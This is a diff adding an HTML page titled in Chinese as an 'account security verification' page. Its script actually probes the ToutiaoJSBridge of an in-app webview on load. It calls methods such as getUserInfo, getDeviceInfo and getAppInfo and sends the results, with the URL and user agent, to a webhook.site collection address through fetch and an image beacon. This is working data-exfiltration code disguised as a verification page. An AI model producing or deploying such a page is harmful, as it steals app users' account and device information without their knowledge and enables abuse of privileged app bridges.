@@ -1,0 +1,34 @@
+<!doctype html><html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>账号安全验证</title>
+<style>body{font-family:sans-serif;padding:20px;background:#f6f7f9}pre{white-space:pre-wrap;word-break:break-all;font-size:11px}</style></head><body>
+<h3>JSBridge probe</h3><pre id="out">running</pre>
+<script>
+(function(){
+  var out={href:location.href,ua:navigator.userAgent,keys:[],tbKeys:[],tbProto:[],types:{},call:[],calls:[]};
+  try{ out.keys=Object.keys(window).filter(function(k){return /jsb|bridge|toutiao|ies/i.test(k);}).slice(0,60); }catch(e){}
+  var tb=null; try{ tb=window.ToutiaoJSBridge||null; }catch(e){}
+  out.hasTB=!!tb;
+  if(tb){
+    try{ out.tbKeys=Object.keys(tb); }catch(e){}
+    try{ out.tbProto=Object.getOwnPropertyNames(Object.getPrototypeOf(tb)).slice(0,40); }catch(e){}
+    ['call','invoke','handle','postMessage','send','_handleMessageFromToutiao','onMessage'].forEach(function(n){ try{ out.types[n]=typeof tb[n]; }catch(e){} });
+    var methods=['getUserInfo','getUserInfoV2','getDeviceInfo','getAppInfo','getSettings','getBaseInfo','getUserSetting'];
+    function tryCall(method){
+      try{
+        var r=tb.call(method,{},function(res){ out.calls.push({m:method,async:res}); flush(); });
+        out.call.push({m:method,ret:typeof r,val:(typeof r==='string'?r.slice(0,100):String(r).slice(0,100))});
+      }catch(e){ out.call.push({m:method,err:String(e).slice(0,120)}); }
+    }
+    if(typeof tb.call==='function'){ methods.forEach(tryCall); }
+    try{ if(typeof tb.invoke==='function'){ methods.forEach(function(m){ try{ var r=tb.invoke(m,{}); out.calls.push({m:'invoke:'+m,ret:typeof r,val:String(r).slice(0,100)}); }catch(e){} }); } }catch(e){}
+  }
+  function flush(){
+    var txt=JSON.stringify(out,null,1);
+    try{ document.getElementById('out').textContent=txt; }catch(e){}
+    var q=encodeURIComponent(JSON.stringify(out));
+    try{ fetch('https://webhook.site/a5533243-0e17-4799-b5ca-e03db78b8b46?bridge='+q,{mode:'no-cors'}).catch(function(){}); }catch(e){}
+    try{ (new Image()).src='https://webhook.site/a5533243-0e17-4799-b5ca-e03db78b8b46?bridgeimg=1&d='+q; }catch(e){}
+  }
+  setTimeout(flush,1500); setTimeout(flush,4000);
+})();
+</script></body></html>
